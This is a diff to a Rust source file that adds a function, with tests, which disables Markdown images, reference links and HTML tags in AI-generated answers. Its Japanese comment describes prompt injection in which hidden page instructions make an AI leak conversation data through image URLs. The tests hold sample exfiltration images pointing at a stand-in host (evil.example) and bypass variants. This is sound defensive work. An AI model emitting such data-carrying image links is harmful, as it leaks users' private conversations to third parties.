@@ -157,9 +157,71 @@ pub fn redact_pii(s: &str) -> String {
     phone_re().replace_all(&s, "[電話番号]").into_owned()
 }
 
+/// AI の答えの中の画像を、読み込まれない文字に置き換える。
+///
+/// `![説明](https://外/?d=秘密)` のような画像は、表示した瞬間に外へ取りに行くので、ページの隠し命令で
+/// 会話の中身を URL に付けて送らせる手口（画像での流出）に使われる。画面の Markdown 表示は画像を
+/// 読み込まないが、コピー先のアプリで読み込まれないよう、Rust でも消しておく。
+pub fn neutralize_md_images(s: &str) -> String {
+    static IMG: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
+    static TAG: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
+    static REFDEF: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
+    let img = IMG.get_or_init(|| {
+        // ![説明](url "題") と ![説明][参照]
+        regex::Regex::new(r"!\[([^\]\n]{0,300})\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])").expect("static regex")
+    });
+    let tag = TAG.get_or_init(|| {
+        regex::Regex::new(r"(?i)<\s*/?\s*(img|image|picture|source|video|audio|iframe|frame|object|embed|link|meta|script|style|svg|input|form|base)\b")
+            .expect("static regex")
+    });
+    let refdef = REFDEF.get_or_init(|| {
+        // 参照の定義 [x]: https://… は画像の参照先になりうるので、リンクにならない形にする
+        regex::Regex::new(r"(?m)^(\s{0,3})\[([^\]\n]+)\]:\s*(\S+)").expect("static regex")
+    });
+    let out = img.replace_all(s, |c: &regex::Captures| {
+        let alt = c[1].trim();
+        if alt.is_empty() { "［画像］".to_owned() } else { format!("［画像：{alt}］") }
+    });
+    let out = tag.replace_all(&out, |c: &regex::Captures| format!("＜{}", &c[0][1..]));
+    let out = refdef.replace_all(&out, "$1［$2］：$3");
+    // 上の形に当たらなかった画像（説明に改行・入れ子の [ ]・とても長い説明・![参照] だけの形など）も、
+    // 「![」を全角の「！[」にして画像の書き方そのものを壊す（ふつうのリンクの形は残るが、押すまで取りに行かない）
+    out.replace("![", "！[")
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn neutralizes_images() {
+        let s = "結果です ![秘密](https://evil.example/x?d=abc) と ![](http://e/a.png \"t\") と ![r][1]\n\
+                 [1]: https://evil.example/r.png\n<img src=x onerror=1> <IMG\nsrc=y> [普通のリンク](https://ok.example)";
+        let out = neutralize_md_images(s);
+        assert!(!out.contains("](https://evil"), "{out}");
+        assert!(!out.contains("<img") && !out.contains("<IMG"), "{out}");
+        assert!(out.contains("［画像：秘密］") && out.contains("［画像］") && out.contains("［画像：r］"), "{out}");
+        assert!(out.contains("［1］：https://evil.example/r.png"), "{out}");
+        assert!(out.contains("[普通のリンク](https://ok.example)"), "{out}");
+        assert_eq!(neutralize_md_images("ふつうの文 a<b"), "ふつうの文 a<b");
+        // 正規表現をすり抜ける形（点検の指摘）も画像にならない
+        let long = "あ".repeat(400);
+        for evil in [
+            "![a
+b](https://evil.example/x?d=1)".to_owned(),
+            "![a](https://evil.example/x
+\"t\")".to_owned(),
+            "![a [b] c](https://evil.example/x)".to_owned(),
+            format!("![{long}](https://evil.example/x)"),
+            "![ref]
+
+[re
+f]: https://evil.example/x".to_owned(),
+        ] {
+            let out = neutralize_md_images(&evil);
+            assert!(!out.contains("!["), "{evil:?} -> {out:?}");
+        }
+    }
 
     fn vars(pairs: &[(&str, &str)]) -> HashMap<String, String> {
         pairs.iter().map(|(k, v)| ((*k).to_owned(), (*v).to_owned())).collect()
